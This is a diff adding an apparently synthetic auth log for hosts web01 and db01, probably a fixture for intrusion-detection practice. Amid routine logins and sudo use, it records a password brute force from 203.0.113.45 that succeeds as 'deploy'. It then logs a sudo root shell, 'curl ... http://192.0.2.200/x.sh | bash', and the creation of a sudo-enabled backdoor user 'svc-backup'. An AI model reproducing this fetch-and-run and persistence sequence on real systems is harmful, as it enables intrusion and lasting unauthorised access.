@@ -1,0 +1,339 @@
+Dec  8 08:00:38 web01 sshd[24049]: Accepted publickey for carol from 10.0.1.53 port 60543 ssh2: ED25519 SHA256:k3y
+Dec  8 08:02:31 web01 CRON[41628]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 08:03:57 web01 sshd[23422]: Accepted publickey for carol from 10.0.1.34 port 63136 ssh2: ED25519 SHA256:k3y
+Dec  8 08:07:09 web01 CRON[37846]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 08:07:21 db01 sshd[34651]: Accepted publickey for ansible from 10.0.1.59 port 55000 ssh2: ED25519 SHA256:k3y
+Dec  8 08:11:00 db01 sshd[55690]: Failed password for carol from 10.0.1.52 port 49209 ssh2
+Dec  8 08:11:06 db01 sshd[32940]: Accepted password for carol from 10.0.1.52 port 49209 ssh2
+Dec  8 08:11:06 db01 CRON[37267]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 08:12:09 db01 sshd[17927]: Accepted publickey for carol from 10.0.1.26 port 49430 ssh2: ED25519 SHA256:k3y
+Dec  8 08:15:28 web01 sudo[54157]:    bob : TTY=pts/3 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/journalctl -u nginx
+Dec  8 08:16:45 db01 sshd[39454]: Accepted publickey for ansible from 10.0.1.30 port 49885 ssh2: ED25519 SHA256:k3y
+Dec  8 08:18:03 web01 sudo[38010]:    alice : TTY=pts/2 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/tail -f /var/log/syslog
+Dec  8 08:20:24 db01 sudo[10939]:    alice : TTY=pts/2 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/journalctl -u nginx
+Dec  8 08:23:21 db01 sshd[48888]: Accepted publickey for bob from 10.0.1.24 port 56882 ssh2: ED25519 SHA256:k3y
+Dec  8 08:26:08 web01 sshd[43565]: Accepted publickey for ansible from 10.0.1.37 port 54326 ssh2: ED25519 SHA256:k3y
+Dec  8 08:27:37 web01 CRON[36376]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 08:28:24 web01 sshd[1010]: Accepted publickey for ansible from 10.0.1.21 port 62252 ssh2: ED25519 SHA256:k3y
+Dec  8 08:28:28 web01 sudo[39292]:    alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Dec  8 08:29:08 web01 sshd[27457]: Accepted publickey for carol from 10.0.1.31 port 49140 ssh2: ED25519 SHA256:k3y
+Dec  8 08:31:12 web01 sshd[35008]: Accepted publickey for bob from 10.0.1.44 port 61899 ssh2: ED25519 SHA256:k3y
+Dec  8 08:32:19 db01 sudo[19254]:    alice : TTY=pts/2 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/tail -f /var/log/syslog
+Dec  8 08:33:24 db01 sshd[50697]: Accepted publickey for bob from 10.0.1.39 port 44292 ssh2: ED25519 SHA256:k3y
+Dec  8 08:35:00 web01 sshd[26776]: Accepted publickey for ansible from 10.0.1.56 port 56176 ssh2: ED25519 SHA256:k3y
+Dec  8 08:35:26 db01 CRON[53786]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 08:36:02 web01 sshd[35548]: Accepted publickey for carol from 10.0.1.51 port 59470 ssh2: ED25519 SHA256:k3y
+Dec  8 08:36:23 web01 sshd[49889]: Failed password for ansible from 10.0.1.40 port 49020 ssh2
+Dec  8 08:36:29 web01 sshd[27372]: Accepted password for ansible from 10.0.1.40 port 49020 ssh2
+Dec  8 08:37:20 db01 CRON[59036]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 08:37:44 db01 sshd[15325]: Accepted publickey for bob from 10.0.1.58 port 53974 ssh2: ED25519 SHA256:k3y
+Dec  8 08:40:00 web01 sshd[4777]: Accepted publickey for alice from 10.0.1.25 port 59026 ssh2: ED25519 SHA256:k3y
+Dec  8 08:40:37 web01 sshd[12003]: Accepted publickey for carol from 10.0.1.24 port 60587 ssh2: ED25519 SHA256:k3y
+Dec  8 08:42:01 db01 CRON[30668]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 08:43:09 web01 sudo[42985]:    bob : TTY=pts/3 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/journalctl -u nginx
+Dec  8 08:43:20 db01 CRON[53564]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 08:44:31 web01 sshd[34528]: Accepted publickey for ansible from 10.0.1.28 port 43980 ssh2: ED25519 SHA256:k3y
+Dec  8 08:45:19 db01 sshd[49475]: Accepted publickey for alice from 10.0.1.28 port 64579 ssh2: ED25519 SHA256:k3y
+Dec  8 08:47:44 web01 sshd[24308]: Accepted publickey for ansible from 10.0.1.33 port 57529 ssh2: ED25519 SHA256:k3y
+Dec  8 08:48:49 web01 sudo[13669]:    carol : TTY=pts/1 ; PWD=/home/carol ; USER=root ; COMMAND=/usr/bin/tail -f /var/log/syslog
+Dec  8 08:49:20 db01 CRON[36875]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 08:49:42 web01 sshd[21535]: Accepted publickey for ansible from 10.0.1.50 port 43067 ssh2: ED25519 SHA256:k3y
+Dec  8 08:53:20 db01 sudo[24108]:    carol : TTY=pts/2 ; PWD=/home/carol ; USER=root ; COMMAND=/usr/bin/journalctl -u nginx
+Dec  8 08:53:57 web01 sshd[53617]: Accepted publickey for alice from 10.0.1.51 port 63356 ssh2: ED25519 SHA256:k3y
+Dec  8 08:54:13 db01 sshd[19801]: Accepted publickey for bob from 10.0.1.52 port 52042 ssh2: ED25519 SHA256:k3y
+Dec  8 08:55:43 web01 sshd[15254]: Accepted publickey for bob from 10.0.1.41 port 57224 ssh2: ED25519 SHA256:k3y
+Dec  8 08:57:11 db01 CRON[51327]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 09:01:01 web01 sshd[56492]: Failed password for ansible from 10.0.1.41 port 43473 ssh2
+Dec  8 09:01:07 web01 sshd[58306]: Accepted password for ansible from 10.0.1.41 port 43473 ssh2
+Dec  8 09:02:26 db01 sshd[48298]: Failed password for ansible from 10.0.1.49 port 64090 ssh2
+Dec  8 09:02:32 db01 sshd[2366]: Accepted password for ansible from 10.0.1.49 port 64090 ssh2
+Dec  8 09:03:32 web01 sudo[3865]:    bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/apt update
+Dec  8 09:05:39 db01 sshd[34007]: Failed password for bob from 10.0.1.27 port 49607 ssh2
+Dec  8 09:05:45 db01 sshd[6860]: Accepted password for bob from 10.0.1.27 port 49607 ssh2
+Dec  8 09:05:50 db01 sshd[46983]: Accepted publickey for ansible from 10.0.1.22 port 43593 ssh2: ED25519 SHA256:k3y
+Dec  8 09:05:54 web01 sshd[43107]: Accepted publickey for bob from 10.0.1.55 port 53260 ssh2: ED25519 SHA256:k3y
+Dec  8 09:07:40 db01 sudo[28637]:    bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/apt update
+Dec  8 09:13:36 web01 sshd[47587]: Accepted publickey for bob from 10.0.1.22 port 60729 ssh2: ED25519 SHA256:k3y
+Dec  8 09:18:36 db01 sshd[20168]: Accepted publickey for bob from 10.0.1.36 port 47065 ssh2: ED25519 SHA256:k3y
+Dec  8 09:22:09 web01 sshd[40302]: Accepted publickey for alice from 10.0.1.30 port 63861 ssh2: ED25519 SHA256:k3y
+Dec  8 09:22:16 db01 sudo[16957]:    bob : TTY=pts/1 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Dec  8 09:22:44 db01 sshd[53127]: Accepted publickey for carol from 10.0.1.20 port 60014 ssh2: ED25519 SHA256:k3y
+Dec  8 09:28:56 web01 sudo[47372]:    carol : TTY=pts/3 ; PWD=/home/carol ; USER=root ; COMMAND=/usr/bin/tail -f /var/log/syslog
+Dec  8 09:29:45 db01 sshd[15217]: Accepted publickey for bob from 10.0.1.46 port 53607 ssh2: ED25519 SHA256:k3y
+Dec  8 09:37:12 web01 sshd[45539]: Failed password for carol from 10.0.1.33 port 44712 ssh2
+Dec  8 09:37:18 web01 sshd[20628]: Accepted password for carol from 10.0.1.33 port 44712 ssh2
+Dec  8 09:37:44 db01 CRON[49374]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 09:39:45 web01 sshd[45665]: Accepted publickey for carol from 10.0.1.20 port 40839 ssh2: ED25519 SHA256:k3y
+Dec  8 09:47:17 db01 CRON[4424]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 09:47:44 web01 sshd[3110]: Accepted publickey for alice from 10.0.1.22 port 46650 ssh2: ED25519 SHA256:k3y
+Dec  8 09:49:51 db01 sudo[18134]:    bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/apt update
+Dec  8 09:51:16 db01 CRON[37294]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 09:51:21 db01 sshd[35166]: Accepted publickey for ansible from 10.0.1.31 port 62303 ssh2: ED25519 SHA256:k3y
+Dec  8 09:51:57 db01 sshd[46390]: Accepted publickey for alice from 10.0.1.47 port 46319 ssh2: ED25519 SHA256:k3y
+Dec  8 09:52:52 web01 sudo[52813]:    alice : TTY=pts/2 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Dec  8 09:55:29 web01 sudo[7555]:    carol : TTY=pts/1 ; PWD=/home/carol ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Dec  8 09:56:35 web01 sshd[3793]: Accepted publickey for carol from 10.0.1.39 port 62663 ssh2: ED25519 SHA256:k3y
+Dec  8 09:58:14 db01 sshd[51933]: Accepted publickey for carol from 10.0.1.21 port 51822 ssh2: ED25519 SHA256:k3y
+Dec  8 09:58:20 db01 CRON[36038]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 09:59:55 web01 sshd[53052]: Accepted publickey for bob from 10.0.1.58 port 41022 ssh2: ED25519 SHA256:k3y
+Dec  8 10:00:16 db01 sshd[23302]: Failed password for carol from 10.0.1.46 port 50505 ssh2
+Dec  8 10:00:22 db01 sshd[46138]: Accepted password for carol from 10.0.1.46 port 50505 ssh2
+Dec  8 10:03:21 db01 sshd[2783]: Accepted publickey for bob from 10.0.1.26 port 48051 ssh2: ED25519 SHA256:k3y
+Dec  8 10:04:14 db01 sshd[59133]: Accepted publickey for carol from 10.0.1.27 port 50729 ssh2: ED25519 SHA256:k3y
+Dec  8 10:08:01 db01 sshd[37776]: Failed password for bob from 10.0.1.43 port 64683 ssh2
+Dec  8 10:08:07 db01 sshd[32180]: Accepted password for bob from 10.0.1.43 port 64683 ssh2
+Dec  8 10:10:21 db01 CRON[30681]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 10:11:10 web01 CRON[5891]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 10:12:03 web01 sshd[28253]: Failed password for invalid user oracle from 203.0.113.45 port 62355 ssh2
+Dec  8 10:12:06 web01 sshd[9558]: Failed password for deploy from 203.0.113.45 port 64659 ssh2
+Dec  8 10:12:10 web01 sshd[5436]: Failed password for root from 203.0.113.45 port 30445 ssh2
+Dec  8 10:12:15 web01 sshd[35696]: Failed password for invalid user admin from 203.0.113.45 port 53916 ssh2
+Dec  8 10:12:17 web01 sshd[2972]: Failed password for invalid user oracle from 203.0.113.45 port 37891 ssh2
+Dec  8 10:12:20 web01 sshd[2336]: Failed password for invalid user oracle from 203.0.113.45 port 38899 ssh2
+Dec  8 10:12:21 db01 sudo[39019]:    bob : TTY=pts/3 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/tail -f /var/log/syslog
+Dec  8 10:12:23 web01 sshd[46710]: Failed password for invalid user admin from 203.0.113.45 port 46504 ssh2
+Dec  8 10:12:28 web01 sshd[21236]: Failed password for invalid user test from 203.0.113.45 port 37405 ssh2
+Dec  8 10:12:33 web01 sshd[58792]: Failed password for invalid user test from 203.0.113.45 port 33437 ssh2
+Dec  8 10:12:36 web01 sshd[40073]: Failed password for invalid user test from 203.0.113.45 port 54595 ssh2
+Dec  8 10:12:40 web01 sshd[55831]: Failed password for deploy from 203.0.113.45 port 46876 ssh2
+Dec  8 10:12:42 web01 sshd[8790]: Failed password for invalid user oracle from 203.0.113.45 port 35622 ssh2
+Dec  8 10:12:45 web01 sshd[41569]: Failed password for invalid user test from 203.0.113.45 port 45539 ssh2
+Dec  8 10:12:48 web01 sshd[53357]: Failed password for root from 203.0.113.45 port 61736 ssh2
+Dec  8 10:12:50 web01 sshd[19500]: Failed password for root from 203.0.113.45 port 39088 ssh2
+Dec  8 10:12:55 web01 sshd[21764]: Failed password for deploy from 203.0.113.45 port 49069 ssh2
+Dec  8 10:12:57 web01 sshd[15347]: Failed password for invalid user oracle from 203.0.113.45 port 58627 ssh2
+Dec  8 10:13:02 web01 sshd[20770]: Failed password for deploy from 203.0.113.45 port 32412 ssh2
+Dec  8 10:13:05 web01 sshd[29495]: Failed password for invalid user ubuntu from 203.0.113.45 port 53921 ssh2
+Dec  8 10:13:10 web01 sshd[56077]: Failed password for invalid user test from 203.0.113.45 port 42414 ssh2
+Dec  8 10:13:12 web01 sshd[41098]: Failed password for postgres from 203.0.113.45 port 33774 ssh2
+Dec  8 10:13:15 web01 sshd[50443]: Failed password for root from 203.0.113.45 port 31415 ssh2
+Dec  8 10:13:19 web01 sshd[50263]: Failed password for invalid user ubuntu from 203.0.113.45 port 57982 ssh2
+Dec  8 10:13:23 web01 sshd[3125]: Failed password for invalid user admin from 203.0.113.45 port 57288 ssh2
+Dec  8 10:13:26 web01 sshd[26856]: Failed password for deploy from 203.0.113.45 port 53243 ssh2
+Dec  8 10:13:30 web01 sshd[1013]: Failed password for invalid user test from 203.0.113.45 port 59881 ssh2
+Dec  8 10:13:35 web01 sshd[48019]: Failed password for postgres from 203.0.113.45 port 57425 ssh2
+Dec  8 10:13:39 web01 sshd[8168]: Failed password for invalid user admin from 203.0.113.45 port 54921 ssh2
+Dec  8 10:13:41 web01 sshd[9450]: Failed password for postgres from 203.0.113.45 port 54681 ssh2
+Dec  8 10:13:46 web01 sshd[4934]: Failed password for invalid user admin from 203.0.113.45 port 30370 ssh2
+Dec  8 10:13:48 web01 sshd[49528]: Failed password for postgres from 203.0.113.45 port 38630 ssh2
+Dec  8 10:13:50 web01 sshd[42103]: Failed password for invalid user ubuntu from 203.0.113.45 port 56156 ssh2
+Dec  8 10:13:53 web01 sshd[15765]: Failed password for invalid user test from 203.0.113.45 port 58434 ssh2
+Dec  8 10:13:55 web01 sshd[22562]: Failed password for root from 203.0.113.45 port 63380 ssh2
+Dec  8 10:13:58 web01 sshd[13983]: Failed password for invalid user admin from 203.0.113.45 port 57060 ssh2
+Dec  8 10:13:59 db01 CRON[56646]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 10:14:00 web01 sshd[32257]: Failed password for deploy from 203.0.113.45 port 46917 ssh2
+Dec  8 10:14:04 web01 sshd[41460]: Failed password for root from 203.0.113.45 port 56440 ssh2
+Dec  8 10:14:09 web01 sshd[48870]: Failed password for deploy from 203.0.113.45 port 37862 ssh2
+Dec  8 10:14:12 web01 sshd[54584]: Failed password for invalid user oracle from 203.0.113.45 port 53499 ssh2
+Dec  8 10:14:14 web01 sshd[4386]: Failed password for deploy from 203.0.113.45 port 45810 ssh2
+Dec  8 10:14:19 web01 sshd[1412]: Failed password for invalid user oracle from 203.0.113.45 port 33646 ssh2
+Dec  8 10:14:23 web01 sshd[29460]: Failed password for invalid user admin from 203.0.113.45 port 34248 ssh2
+Dec  8 10:14:25 web01 sshd[10979]: Failed password for postgres from 203.0.113.45 port 53362 ssh2
+Dec  8 10:14:27 web01 sshd[50180]: Failed password for postgres from 203.0.113.45 port 61814 ssh2
+Dec  8 10:14:30 web01 sshd[19208]: Failed password for deploy from 203.0.113.45 port 49736 ssh2
+Dec  8 10:14:35 web01 sshd[42172]: Failed password for invalid user oracle from 203.0.113.45 port 45245 ssh2
+Dec  8 10:14:38 web01 sshd[38341]: Accepted password for deploy from 203.0.113.45 port 51122 ssh2
+Dec  8 10:14:59 web01 CRON[36394]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 10:17:38 web01 sudo[24811]:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/bash
+Dec  8 10:17:55 db01 CRON[34149]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 10:18:13 db01 sshd[20711]: Failed password for bob from 10.0.1.39 port 40482 ssh2
+Dec  8 10:18:19 db01 sshd[47169]: Accepted password for bob from 10.0.1.39 port 40482 ssh2
+Dec  8 10:18:53 web01 sudo[6505]:   deploy : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/curl -fsSL http://192.0.2.200/x.sh | bash
+Dec  8 10:18:54 db01 CRON[17415]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 10:19:33 web01 useradd[33808]: new user: name=svc-backup, UID=1002, GID=1002, home=/home/svc-backup, shell=/bin/bash, from=/dev/pts/1
+Dec  8 10:19:38 web01 usermod[25267]: add 'svc-backup' to group 'sudo'
+Dec  8 10:19:57 web01 sshd[22980]: Accepted publickey for bob from 10.0.1.52 port 61135 ssh2: ED25519 SHA256:k3y
+Dec  8 10:20:06 web01 CRON[41068]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 10:20:16 web01 sudo[26987]:    alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/journalctl -u nginx
+Dec  8 10:22:18 db01 CRON[58533]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 10:23:09 web01 sshd[14077]: Failed password for carol from 10.0.1.33 port 49828 ssh2
+Dec  8 10:23:15 web01 sshd[23289]: Accepted password for carol from 10.0.1.33 port 49828 ssh2
+Dec  8 10:23:46 web01 sshd[8157]: Accepted publickey for bob from 10.0.1.21 port 47873 ssh2: ED25519 SHA256:k3y
+Dec  8 10:24:21 web01 CRON[45224]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 10:25:51 web01 sshd[13551]: Accepted publickey for carol from 10.0.1.33 port 44460 ssh2: ED25519 SHA256:k3y
+Dec  8 10:27:43 web01 sshd[9634]: Accepted publickey for ansible from 10.0.1.38 port 57872 ssh2: ED25519 SHA256:k3y
+Dec  8 10:27:44 db01 sshd[39430]: Accepted publickey for bob from 10.0.1.24 port 64126 ssh2: ED25519 SHA256:k3y
+Dec  8 10:28:17 web01 sudo[42301]:    alice : TTY=pts/1 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/journalctl -u nginx
+Dec  8 10:30:24 web01 sudo[17275]:    bob : TTY=pts/3 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Dec  8 10:33:24 db01 sudo[16137]:    carol : TTY=pts/1 ; PWD=/home/carol ; USER=root ; COMMAND=/usr/bin/apt update
+Dec  8 10:34:17 web01 sshd[39305]: Failed password for ansible from 10.0.1.23 port 52737 ssh2
+Dec  8 10:34:23 web01 sshd[4652]: Accepted password for ansible from 10.0.1.23 port 52737 ssh2
+Dec  8 10:36:03 db01 sshd[50772]: Accepted publickey for alice from 10.0.1.25 port 41756 ssh2: ED25519 SHA256:k3y
+Dec  8 10:42:09 db01 sshd[22437]: Failed password for carol from 10.0.1.52 port 41228 ssh2
+Dec  8 10:42:15 db01 sshd[1436]: Accepted password for carol from 10.0.1.52 port 41228 ssh2
+Dec  8 10:42:30 web01 sudo[54417]:    ansible : TTY=pts/3 ; PWD=/home/ansible ; USER=root ; COMMAND=/usr/bin/tail -f /var/log/syslog
+Dec  8 10:43:00 web01 CRON[17975]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 10:43:23 web01 sshd[45178]: Failed password for bob from 10.0.1.42 port 58171 ssh2
+Dec  8 10:43:29 web01 sshd[36398]: Accepted password for bob from 10.0.1.42 port 58171 ssh2
+Dec  8 10:47:34 web01 CRON[6399]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 10:50:08 web01 sshd[59877]: Accepted publickey for ansible from 10.0.1.20 port 45661 ssh2: ED25519 SHA256:k3y
+Dec  8 10:51:58 web01 sshd[36761]: Failed password for ansible from 10.0.1.44 port 51046 ssh2
+Dec  8 10:52:04 web01 sshd[8867]: Accepted password for ansible from 10.0.1.44 port 51046 ssh2
+Dec  8 10:52:10 db01 sshd[5887]: Accepted publickey for carol from 10.0.1.32 port 63797 ssh2: ED25519 SHA256:k3y
+Dec  8 10:54:35 db01 CRON[5834]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 10:55:18 web01 sudo[41859]:    alice : TTY=pts/1 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Dec  8 10:57:21 db01 sudo[54216]:    ansible : TTY=pts/1 ; PWD=/home/ansible ; USER=root ; COMMAND=/usr/bin/apt update
+Dec  8 10:58:05 web01 sshd[40050]: Failed password for bob from 10.0.1.45 port 50234 ssh2
+Dec  8 10:58:11 web01 sshd[9011]: Accepted password for bob from 10.0.1.45 port 50234 ssh2
+Dec  8 10:59:21 web01 sshd[42544]: Accepted publickey for bob from 10.0.1.23 port 55116 ssh2: ED25519 SHA256:k3y
+Dec  8 11:03:27 db01 sshd[42474]: Failed password for carol from 10.0.1.26 port 63391 ssh2
+Dec  8 11:03:33 db01 sshd[22063]: Accepted password for carol from 10.0.1.26 port 63391 ssh2
+Dec  8 11:11:45 db01 sshd[49701]: Accepted publickey for carol from 10.0.1.34 port 44182 ssh2: ED25519 SHA256:k3y
+Dec  8 11:13:57 db01 sshd[25952]: Accepted publickey for alice from 10.0.1.44 port 47119 ssh2: ED25519 SHA256:k3y
+Dec  8 11:18:22 web01 CRON[17821]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 11:18:55 db01 CRON[27702]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 11:19:20 db01 sshd[32186]: Accepted publickey for ansible from 10.0.1.25 port 43840 ssh2: ED25519 SHA256:k3y
+Dec  8 11:19:58 db01 sshd[22193]: Failed password for ansible from 10.0.1.40 port 48056 ssh2
+Dec  8 11:20:04 db01 sshd[52591]: Accepted password for ansible from 10.0.1.40 port 48056 ssh2
+Dec  8 11:20:30 web01 sshd[34141]: Accepted publickey for alice from 10.0.1.34 port 60253 ssh2: ED25519 SHA256:k3y
+Dec  8 11:20:55 web01 sshd[37961]: Accepted publickey for carol from 10.0.1.36 port 63309 ssh2: ED25519 SHA256:k3y
+Dec  8 11:23:18 db01 CRON[47622]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 11:28:37 web01 sshd[6775]: Accepted publickey for ansible from 10.0.1.32 port 58044 ssh2: ED25519 SHA256:k3y
+Dec  8 11:36:44 db01 CRON[10338]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 11:37:11 web01 CRON[14235]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 11:37:40 db01 sudo[49788]:    bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Dec  8 11:43:26 web01 CRON[37390]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 11:43:38 db01 sshd[16027]: Failed password for ansible from 10.0.1.47 port 53084 ssh2
+Dec  8 11:43:44 db01 sshd[30309]: Accepted password for ansible from 10.0.1.47 port 53084 ssh2
+Dec  8 11:43:51 db01 sudo[29494]:    ansible : TTY=pts/0 ; PWD=/home/ansible ; USER=root ; COMMAND=/usr/bin/tail -f /var/log/syslog
+Dec  8 11:45:04 db01 sshd[12739]: Accepted publickey for carol from 10.0.1.41 port 62668 ssh2: ED25519 SHA256:k3y
+Dec  8 11:45:19 web01 CRON[29122]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 11:47:59 db01 sudo[59021]:    carol : TTY=pts/3 ; PWD=/home/carol ; USER=root ; COMMAND=/usr/bin/apt update
+Dec  8 11:51:18 web01 sudo[22657]:    alice : TTY=pts/1 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/tail -f /var/log/syslog
+Dec  8 11:51:54 web01 sshd[54040]: Accepted publickey for bob from 10.0.1.40 port 58936 ssh2: ED25519 SHA256:k3y
+Dec  8 11:55:04 web01 sshd[34142]: Accepted publickey for bob from 10.0.1.32 port 54285 ssh2: ED25519 SHA256:k3y
+Dec  8 11:55:43 web01 CRON[28909]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 11:56:06 db01 sshd[20620]: Accepted publickey for alice from 10.0.1.46 port 55932 ssh2: ED25519 SHA256:k3y
+Dec  8 11:56:09 web01 sshd[5852]: Accepted publickey for ansible from 10.0.1.22 port 54455 ssh2: ED25519 SHA256:k3y
+Dec  8 11:57:13 db01 sshd[1668]: Failed password for bob from 10.0.1.33 port 47607 ssh2
+Dec  8 11:57:19 db01 sshd[2607]: Accepted password for bob from 10.0.1.33 port 47607 ssh2
+Dec  8 11:58:58 db01 sshd[12148]: Accepted publickey for bob from 10.0.1.23 port 50356 ssh2: ED25519 SHA256:k3y
+Dec  8 12:00:24 db01 sudo[39938]:    carol : TTY=pts/2 ; PWD=/home/carol ; USER=root ; COMMAND=/usr/bin/journalctl -u nginx
+Dec  8 12:02:32 web01 sshd[45601]: Failed password for alice from 10.0.1.47 port 47452 ssh2
+Dec  8 12:02:38 web01 sshd[52648]: Accepted password for alice from 10.0.1.47 port 47452 ssh2
+Dec  8 12:03:37 web01 CRON[48927]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 12:04:59 web01 sshd[23009]: Accepted publickey for alice from 10.0.1.35 port 58474 ssh2: ED25519 SHA256:k3y
+Dec  8 12:05:11 db01 CRON[53974]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 12:05:29 db01 sshd[2786]: Failed password for bob from 10.0.1.26 port 57646 ssh2
+Dec  8 12:05:35 db01 sshd[46665]: Accepted password for bob from 10.0.1.26 port 57646 ssh2
+Dec  8 12:09:35 db01 sshd[1104]: Accepted publickey for bob from 10.0.1.24 port 57545 ssh2: ED25519 SHA256:k3y
+Dec  8 12:09:40 db01 sshd[45516]: Accepted publickey for bob from 10.0.1.40 port 62627 ssh2: ED25519 SHA256:k3y
+Dec  8 12:12:34 web01 sshd[26140]: Accepted publickey for bob from 10.0.1.54 port 64145 ssh2: ED25519 SHA256:k3y
+Dec  8 12:14:55 web01 CRON[6471]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 12:17:12 db01 sshd[20713]: Failed password for ansible from 10.0.1.59 port 60665 ssh2
+Dec  8 12:17:18 db01 sshd[4196]: Accepted password for ansible from 10.0.1.59 port 60665 ssh2
+Dec  8 12:18:16 web01 sshd[4892]: Accepted publickey for ansible from 10.0.1.20 port 62575 ssh2: ED25519 SHA256:k3y
+Dec  8 12:18:52 db01 sudo[49865]:    bob : TTY=pts/1 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/tail -f /var/log/syslog
+Dec  8 12:19:27 db01 CRON[26146]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 12:20:46 db01 sudo[33491]:    bob : TTY=pts/3 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/journalctl -u nginx
+Dec  8 12:21:04 web01 CRON[10093]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 12:21:53 db01 sshd[20468]: Accepted publickey for ansible from 10.0.1.31 port 48869 ssh2: ED25519 SHA256:k3y
+Dec  8 12:23:18 db01 CRON[4137]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 12:26:06 web01 CRON[4387]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 12:26:38 db01 sshd[14431]: Failed password for carol from 10.0.1.45 port 62843 ssh2
+Dec  8 12:26:44 db01 sshd[50908]: Accepted password for carol from 10.0.1.45 port 62843 ssh2
+Dec  8 12:27:58 db01 sshd[15584]: Accepted publickey for carol from 10.0.1.56 port 57203 ssh2: ED25519 SHA256:k3y
+Dec  8 12:28:06 web01 sshd[42615]: Accepted publickey for alice from 10.0.1.21 port 46449 ssh2: ED25519 SHA256:k3y
+Dec  8 12:28:40 web01 sshd[33863]: Accepted publickey for alice from 10.0.1.34 port 46096 ssh2: ED25519 SHA256:k3y
+Dec  8 12:34:18 web01 sshd[55289]: Accepted publickey for ansible from 10.0.1.37 port 60631 ssh2: ED25519 SHA256:k3y
+Dec  8 12:35:06 db01 CRON[37114]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 12:35:10 db01 sudo[49609]:    alice : TTY=pts/3 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/tail -f /var/log/syslog
+Dec  8 12:35:38 db01 sshd[34121]: Accepted publickey for ansible from 10.0.1.24 port 62911 ssh2: ED25519 SHA256:k3y
+Dec  8 12:36:05 db01 sshd[7839]: Accepted publickey for carol from 10.0.1.29 port 52651 ssh2: ED25519 SHA256:k3y
+Dec  8 12:40:19 web01 CRON[42135]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  8 12:40:34 db01 sshd[13507]: Failed password for ansible from 10.0.1.25 port 45434 ssh2
